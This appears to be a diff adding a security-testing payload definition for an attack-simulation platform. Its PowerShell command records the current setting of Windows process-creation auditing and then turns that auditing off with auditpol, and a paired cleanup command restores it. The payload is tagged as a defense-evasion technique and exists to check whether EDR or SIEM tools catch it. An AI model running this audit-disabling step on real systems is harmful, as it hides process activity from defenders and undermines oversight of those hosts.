@@ -1,0 +1,39 @@
+{
+  "command_content": "$ErrorActionPreference = 'Continue'\n$sub = '{0CCE922B-69AE-11D9-BED3-505054503030}'\n$label = 'Detailed Tracking / Process Creation'\n$stateFile = Join-Path $env:TEMP ('audit-subcategory-' + ($sub -replace '[{}]','') + '-state.txt')\nfunction Read-Setting {\n  $rows = @(& auditpol /get /subcategory:\"$sub\" /r 2>&1 | ForEach-Object { [string]$_ } | Where-Object { $_ -and $_.Trim() })\n  if ($rows.Count -lt 2) { return '' }\n  $head = $rows[0].Split(',')\n  $idx = -1\n  for ($c = 0; $c -lt $head.Count; $c++) { if ($head[$c].Trim() -eq 'Inclusion Setting') { $idx = $c } }\n  foreach ($r in $rows) { if ($r -like \"*$sub*\") { $f = $r.Split(','); if ($idx -ge 0 -and $f.Count -gt $idx) { return $f[$idx].Trim() } } }\n  return ''\n}\n$valid = @('No Auditing','Success','Failure','Success and Failure')\n$prior = Read-Setting\nWrite-Output ('[*] audit subcategory: ' + $label + ' ' + $sub)\nWrite-Output ('[*] prior audit setting: ' + $prior)\nif ($valid -notcontains $prior) { Write-Output '[!] prior audit setting could not be read: no change made'; exit 0 }\nSet-Content -LiteralPath $stateFile -Value ($sub + '|' + $prior) -Encoding ASCII -ErrorAction SilentlyContinue\n$recorded = $false\nif (Test-Path -LiteralPath $stateFile) { $back = @(Get-Content -LiteralPath $stateFile -ErrorAction SilentlyContinue); if ($back.Count -gt 0 -and ([string]$back[0]) -eq ($sub + '|' + $prior)) { $recorded = $true } }\nif (-not $recorded) { Write-Output '[!] prior audit setting could not be recorded: no change made'; exit 0 }\nWrite-Output ('[*] prior audit setting recorded at: ' + $stateFile)\ntry { & auditpol /set /subcategory:\"$sub\" /success:disable /failure:disable 2>&1 | Out-Null } catch { }\n$now = Read-Setting\nif ($now -eq 'No Auditing') { Write-Output ('[+] audit subcategory ' + $label + ' is now at: No Auditing (previous setting: ' + $prior + ')') } else { Write-Output ('[*] audit subcategory ' + $label + ' still at: ' + $now + ' (previous setting: ' + $prior + '); elevation may be required or the change was blocked') }\nWrite-Output '[*] scope of this step: the single audit subcategory named above'\nexit 0",
+  "command_executor": "psh",
+  "payload_attack_patterns": [
+    "T1562.001"
+  ],
+  "payload_cleanup_command": "$ErrorActionPreference = 'SilentlyContinue'\n$sub = '{0CCE922B-69AE-11D9-BED3-505054503030}'\n$stateFile = Join-Path $env:TEMP ('audit-subcategory-' + ($sub -replace '[{}]','') + '-state.txt')\nfunction Read-Setting {\n  $rows = @(& auditpol /get /subcategory:\"$sub\" /r 2>&1 | ForEach-Object { [string]$_ } | Where-Object { $_ -and $_.Trim() })\n  if ($rows.Count -lt 2) { return '' }\n  $head = $rows[0].Split(',')\n  $idx = -1\n  for ($c = 0; $c -lt $head.Count; $c++) { if ($head[$c].Trim() -eq 'Inclusion Setting') { $idx = $c } }\n  foreach ($r in $rows) { if ($r -like \"*$sub*\") { $f = $r.Split(','); if ($idx -ge 0 -and $f.Count -gt $idx) { return $f[$idx].Trim() } } }\n  return ''\n}\n$valid = @('No Auditing','Success','Failure','Success and Failure')\n$target = ''\nif (Test-Path -LiteralPath $stateFile) { $raw = @(Get-Content -LiteralPath $stateFile -ErrorAction SilentlyContinue); if ($raw.Count -gt 0 -and $raw[0]) { $parts = ([string]$raw[0]).Split('|'); if ($parts.Count -ge 2) { $target = $parts[1].Trim() } } }\n$current = Read-Setting\nif ($valid -notcontains $target) { if ($current -eq 'No Auditing') { $target = 'Success and Failure'; Write-Output '[*] no usable record of the prior setting: restoring the documented default (success and failure auditing enabled)' } else { Write-Output '[*] no recorded prior audit setting: nothing to restore' } }\nif (($valid -contains $target) -and ($current -ne $target)) { $succ = 'disable'; $fail = 'disable'; if ($target -eq 'Success') { $succ = 'enable' }; if ($target -eq 'Failure') { $fail = 'enable' }; if ($target -eq 'Success and Failure') { $succ = 'enable'; $fail = 'enable' }; try { & auditpol /set /subcategory:\"$sub\" ('/success:' + $succ) ('/failure:' + $fail) 2>&1 | Out-Null } catch { } }\n$current = Read-Setting\nif (Test-Path -LiteralPath $stateFile) { Remove-Item -LiteralPath $stateFile -Force -ErrorAction SilentlyContinue }\n$res = 0\nif (($valid -contains $target) -and ($current -ne $target) -and ($current -ne '')) { $res = $res + 1 }\nif (Test-Path -LiteralPath $stateFile) { $res = $res + 1 }\nWrite-Output ('[*] audit subcategory ' + $sub + ' setting=' + $current + ' (restore target: ' + $target + ')')\nWrite-Output ('[*] residual artifacts: ' + $res)\nexit 0",
+  "payload_cleanup_executor": "psh",
+  "payload_description": "Impairs the operating system's own auditing surface. Reads the current setting of a single Windows audit subcategory (Detailed Tracking / Process Creation, GUID {0CCE922B-69AE-11D9-BED3-505054503030}) from the Inclusion Setting column of the audit policy report, as one of the labels No Auditing, Success, Failure or Success and Failure, prints that label and writes it to a per-subcategory state file under the temporary directory, then turns that one subcategory off with auditpol so process-creation audit events stop being generated. The change is applied only once the prior label has been read back from the state file. The cleanup maps the recorded label back to auditpol, re-applies it when the current setting differs, falls back to success and failure auditing enabled when the record is unusable and the subcategory is off, removes the state file, reports the residual artifact count and exits 0 whether the change was applied, already reverted or blocked by a control.",
+  "payload_domains": [
+    {
+      "domain_color": "#389CFF",
+      "domain_name": "Endpoint"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION",
+    "PREVENTION"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "SIEM",
+      "XDR"
+    ],
+    "PREVENTION": [
+      "EDR",
+      "XDR"
+    ]
+  },
+  "payload_external_id": "4740b39c-c7e7-54a0-a34e-9539d637ec1b",
+  "payload_name": "Turn off process creation auditing for one subcategory",
+  "payload_platforms": [
+    "Windows"
+  ],
+  "payload_type": "Command"
+}
